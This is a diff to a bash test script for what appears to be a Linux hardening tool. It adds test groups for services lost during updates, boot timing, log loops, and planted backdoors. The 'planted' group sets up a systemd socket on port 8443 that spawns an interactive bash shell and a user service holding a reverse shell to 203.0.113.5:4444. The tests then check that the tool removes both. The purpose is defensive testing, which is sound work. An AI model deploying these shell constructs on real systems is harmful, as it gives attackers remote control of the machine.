@@ -201,6 +201,58 @@ boot)     # what a restart would change, options outside sshd_config, and servic
   check "extra rules are deleted, routed ones too" no grep -qE '4444|FWD' < <(ufw status); undo; check "...and come back with --undo" grep -q 4444 < <(ufw status); mv /root/cp-super/backups/"$(ls /root/cp-super/backups | tail -n1)" /tmp/
   undo; sleep 2; check "UFW does not start at boot again after --undo" no systemctl is-enabled ufw; check "--undo starts the foreign service again" web 127.0.0.1:9001/ 200
   ;;
+lost)     # an update stops a service and does not start it again (openssh-server on Mint 22 and Ubuntu 24.04)
+  only; systemctl start ssh cron; systemctl enable cron; systemctl disable ssh; sleep 1; check "(plant) SSH runs, but only on demand" active ssh
+  cat > /root/lost.sh <<'E'
+source "$SCRIPT"; NO_COLOR=1; setup_colors; init_workdir; set +e; MODE=apply; CRITICAL_SERVICES=ssh; before="$(running_services)"
+systemctl stop ssh cron; systemctl stop "$1"; start_lost_services "$before"
+E
+  systemctl list-unit-files postgresql.service nginx.service --no-legend | awk '{print $1}' | head -n 1 > /root/other; read -r other < /root/other; systemctl start "$other"; systemctl disable "$other"
+  SCRIPT="$S" bash /root/lost.sh "$other" > /root/lost.txt 2>&1; cut -c1-200 /root/lost.txt
+  check "SSH is a critical service and runs again" active ssh; check "...an enabled service too" active cron; check "...one that is neither stays off" no active "$other"
+  ;;
+planted)  # traps of a hard practice image: a socket that starts a template, hidden jobs, a second SSH port, database accounts of removed people
+  only mariadb; conf "ssh mysql"; useradd -m vex 2>/dev/null; systemctl start mariadb cron ssh
+  printf '[Socket]\nListenStream=8443\nAccept=yes\n[Install]\nWantedBy=sockets.target\n' > /etc/systemd/system/web-notify.socket
+  printf '[Service]\nExecStart=-/bin/bash -i\nStandardInput=socket\n' > /etc/systemd/system/web-notify@.service
+  printf '[Socket]\nListenStream=8444\nAccept=yes\n[Install]\nWantedBy=sockets.target\n' > /etc/systemd/system/shop.socket
+  printf '[Service]\nExecStart=-/usr/bin/date\nStandardOutput=socket\n' > /etc/systemd/system/shop@.service
+  systemctl daemon-reload; systemctl enable --now web-notify.socket shop.socket
+  mkdir -p /home/vex/.config/systemd/user; printf '[Service]\nExecStart=/bin/bash -c "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"\n' > /home/vex/.config/systemd/user/update-helper.service; chown -R vex: /home/vex
+  printf '*/5 * * * * root /usr/bin/true\n' > /etc/cron.d/.sync; printf 'Port 22\nPort 2222\n' >> /etc/ssh/sshd_config; systemctl restart ssh
+  mysql -e "CREATE DATABASE shop; CREATE USER vex@localhost IDENTIFIED BY 'x'; GRANT ALL ON *.* TO vex@localhost; CREATE USER shop@localhost IDENTIFIED BY 'x'; GRANT ALL ON shop.* TO shop@localhost;"
+  sleep 1; port() { ss -tlnH | awk '{print $4}' | grep -q ":$1\$"; }
+  check "(plant) all traps are set" sh -c 'for p in 22 2222 8443 8444; do ss -tlnH | grep -q ":$p " || exit 1; done'
+  printf 'Critical services:\nSSH (port 22)\nMySQL\n' > /root/readme.txt
+  run 'Delete vex|vex|web-notify|update-helper|hidden file|Take port|Delete the database account|Enforce UFW' --apply --readme /root/readme.txt --only users,firewall,services,apps,backdoors
+  check "the socket that starts a shell is closed" no port 8443; check "...its files are gone" no ls /etc/systemd/system/web-notify.socket "/etc/systemd/system/web-notify@.service"
+  check "a socket of a harmless service still answers" port 8444
+  check "the user service of a removed account is gone" no test -e /home/vex/.config/systemd/user/update-helper.service
+  check "a hidden timed job is gone" no test -e /etc/cron.d/.sync; check "...the one of the package stays" test -e /etc/cron.d/.placeholder
+  check "SSH listens only on the port in the README" port 22; check "...not on the second one" no port 2222; check "...and runs" active ssh
+  accs="$(mysql -N -B -e 'SELECT User FROM mysql.user')"; check "the database account of the removed person is gone" no grep -qx vex <<< "$accs"; check "...the one of the shop stays" grep -qx shop <<< "$accs"
+  grep -aE 'web-notify|2222|\.sync|vex@|NOT \(fully' /tmp/out | sed 's/\x1b\[[0-9;]*m//g' | cut -c1-200
+  undo; sleep 1; check "--undo: both files are back" ls /etc/systemd/system/web-notify.socket /etc/cron.d/.sync
+  ;;
+early)    # a service that is too early at boot: it failed, and works later without any change
+  only nginx; conf "ssh nginx"; systemctl enable nginx; printf 'server { listen 8099; location / { proxy_pass http://later.test:80; } }\n' > /etc/nginx/conf.d/up.conf; systemctl restart nginx; sleep 1
+  check "(plant) nginx failed: it does not find a name yet" systemctl is-failed nginx; echo '127.0.0.1 later.test' >> /etc/hosts
+  run 'again|critical service .nginx|wait for the network' --apply --only services; check "it runs again" active nginx; check "...and waits for the network from now on" grep -q network-online /etc/systemd/system/nginx.service.d/ccp-later.conf
+  check "...systemd knows it" sh -c 'systemctl show nginx -p Restart --value | grep -qx on-failure'
+  # the same fault once more: this time it repairs itself
+  grep -v later.test /etc/hosts > /tmp/h; cat /tmp/h > /etc/hosts; systemctl stop nginx; systemctl start nginx --no-block; sleep 3; check "(plant) it cannot start" no active nginx; echo '127.0.0.1 later.test' >> /etc/hosts; sleep 9; check "it starts by itself as soon as the name is there" active nginx
+  undo; check "--undo: the file for systemd is gone" no test -e /etc/systemd/system/nginx.service.d/ccp-later.conf
+  ;;
+loop)     # Filebeat -> Logstash -> system log -> Filebeat, played by two small services
+  only; conf "ssh logstash filebeat"; mkdir -p /etc/filebeat/modules.d /etc/logstash; printf 'output.logstash:\n  hosts: ["localhost:5044"]\n' > /etc/filebeat/filebeat.yml; touch /etc/filebeat/modules.d/system.yml
+  # like the real pair: for each new line of the log, one error that repeats the line
+  printf '#!/bin/bash\ntail -n 0 -F /var/log/syslog 2>/dev/null | while IFS= read -r l; do echo "WARN could not index: ${l:0:300}"; done\n' > /opt/ls.sh; chmod 755 /opt/ls.sh
+  printf '[Service]\nExecStart=/opt/ls.sh\nSyslogIdentifier=logstash\n' > /etc/systemd/system/logstash.service; systemctl daemon-reload; systemctl enable --now rsyslog; systemctl start logstash; sleep 2
+  size() { stat -c %s /var/log/syslog; }; for i in $(seq 40); do logger -t test "first message $i, long enough to look like a real one: $(printf 'x%.0s' $(seq 150))"; done; sleep 4; a=$(size); sleep 4; b=$(size); check "(plant) the log grows without end ($(( (b - a) / 4 )) bytes a second)" test $((b - a)) -gt 1500
+  run 'Leave the messages' --apply --only logging; check "the circle is named" out 'around in a circle'; sleep 2; a=$(size); logger -t test "second message"; sleep 5; b=$(size); check "the log does not grow any more ($((b - a)) bytes)" test $((b - a)) -lt 500
+  check "...other messages still arrive" grep -q 'second message' /var/log/syslog; check "...Logstash still runs, its messages are in the journal" sh -c 'systemctl is-active -q logstash && journalctl -u logstash -n 5 | grep -q "could not index.*second message"'
+  systemctl restart rsyslog; logger -t test "third message"; sleep 4; a=$(size); sleep 4; check "...also after a restart of the log service" test $(( $(size) - a )) -lt 500; systemctl stop logstash
+  ;;
 *) echo "Unknown group: ${1:-}" >&2; exit 2 ;;
 esac
 exit "$FAILED"
